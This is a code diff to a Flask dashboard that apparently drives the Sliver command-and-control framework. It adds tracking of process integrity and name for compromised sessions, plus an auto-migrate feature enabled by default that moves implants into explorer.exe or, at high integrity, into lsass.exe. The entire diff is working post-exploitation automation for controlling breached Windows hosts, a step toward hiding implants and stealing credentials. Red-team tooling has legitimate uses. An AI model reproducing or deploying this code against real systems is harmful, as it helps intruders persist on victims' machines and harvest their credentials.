@@ -16,6 +16,27 @@ bp = Blueprint("dashboard", __name__)
 # so we don't spam whoami on every dashboard refresh
 _enrichment_pending = set()
 
+# Track which sessions we've already attempted auto-migration for
+_migration_attempted = set()
+
+# Auto-migrate target process by integrity level
+_MIGRATE_TARGETS = {
+    "medium": "explorer.exe",
+    "high": "lsass.exe",
+}
+
+
+def _is_auto_migrate_enabled():
+    """Check if auto-migrate is enabled in config (default: true)."""
+    try:
+        db = get_db()
+        row = db.execute("SELECT value FROM config WHERE key='auto_migrate'").fetchone()
+        if row is None:
+            return True  # Default enabled
+        return row["value"].lower() in ("true", "1", "yes")
+    except Exception:
+        return True
+
 
 def _get_priv_map():
     """Load privilege levels from DB for sessions and beacons."""
@@ -31,16 +52,56 @@ def _get_priv_map():
     return priv_map
 
 
+def _get_process_map():
+    """Load process integrity and name from DB for sessions and beacons.
+
+    Returns a dict of {target_id: (integrity, process_name)}.
+    """
+    process_map = {}
+    try:
+        db = get_db()
+        for row in db.execute(
+            "SELECT id, process_integrity, process_name FROM sessions "
+            "WHERE process_integrity IS NOT NULL OR process_name IS NOT NULL"
+        ).fetchall():
+            process_map[row["id"]] = (row["process_integrity"] or "", row["process_name"] or "")
+        for row in db.execute(
+            "SELECT id, process_integrity, process_name FROM beacons "
+            "WHERE process_integrity IS NOT NULL OR process_name IS NOT NULL"
+        ).fetchall():
+            process_map[row["id"]] = (row["process_integrity"] or "", row["process_name"] or "")
+    except Exception:
+        pass
+    return process_map
+
+
 async def _enrich_target(target_id, target_type, table):
-    """Background task: detect privilege level and store in DB."""
+    """Background task: detect privilege level, process integrity and name, store in DB.
+
+    For sessions, also triggers auto-migration if enabled and integrity level matches.
+    """
     try:
         priv_level = await sliver_client.detect_privilege_level(target_id, target_type)
+        process_integrity, process_name = await sliver_client.get_process_info(target_id, target_type)
         execute_write(
-            f"INSERT INTO {table} (id, priv_level) VALUES (?, ?) "
-            f"ON CONFLICT(id) DO UPDATE SET priv_level = excluded.priv_level",
-            (target_id, priv_level),
+            f"INSERT INTO {table} (id, priv_level, process_integrity, process_name) VALUES (?, ?, ?, ?) "
+            f"ON CONFLICT(id) DO UPDATE SET priv_level = excluded.priv_level, "
+            f"process_integrity = excluded.process_integrity, process_name = excluded.process_name",
+            (target_id, priv_level, process_integrity, process_name),
         )
-        logger.info(f"Auto-enriched {target_type} {target_id[:8]}: {priv_level}")
+        logger.info(f"Auto-enriched {target_type} {target_id[:8]}: priv={priv_level}, integrity={process_integrity}, process={process_name}")
+
+        # Auto-migrate sessions based on integrity level
+        if target_type == "session" and target_id not in _migration_attempted:
+            _migration_attempted.add(target_id)
+            if _is_auto_migrate_enabled() and process_integrity:
+                migrate_target = _MIGRATE_TARGETS.get(process_integrity.lower())
+                if migrate_target:
+                    try:
+                        await sliver_client.migrate_session(target_id, migrate_target)
+                        logger.info(f"Auto-migrated session {target_id[:8]} to {migrate_target} (integrity={process_integrity})")
+                    except Exception as me:
+                        logger.warning(f"Auto-migrate failed for session {target_id[:8]} to {migrate_target}: {me}")
     except Exception as e:
         logger.debug(f"Auto-enrich failed for {target_type} {target_id[:8]}: {e}")
     finally:
@@ -120,6 +181,7 @@ def index():
     recent_ops = task_manager.get_recent_operations(limit=10)
     recent_ops = _enrich_ops(recent_ops, sessions, beacons)
     priv_map = _get_priv_map()
+    process_map = _get_process_map()
 
     # Auto-enrich any Windows targets missing privilege info
     if connected:
@@ -135,4 +197,5 @@ def index():
         version=version,
         recent_ops=recent_ops,
         priv_map=priv_map,
+        process_map=process_map,
     )
